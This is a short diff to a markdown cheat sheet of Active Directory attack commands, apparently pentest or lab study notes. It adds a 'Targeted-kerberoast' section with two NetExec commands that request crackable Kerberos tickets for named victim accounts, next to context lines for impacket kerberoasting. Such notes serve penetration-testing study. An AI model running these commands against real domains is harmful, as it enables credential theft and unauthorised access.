@@ -91,6 +91,14 @@ impacket-GetUserSPNs -dc-ip 172.16.5.5 INLANEFREIGHT.LOCAL/forend -request-user 
 vim -r .file.swp
 ```
 
+## Targeted-kerberoast
+
+```bash
+nxc ldap 192.168.0.104 -u harry -p pass --kerberoasting output.txt --targeted-kerberoast victim1 victim2
+
+nxc ldap 192.168.0.104 -u harry -p pass --kerberoasting output.txt --targeted-kerberoast users.list
+```
+
 ## AS-REP Roasting
 `
 ```bash
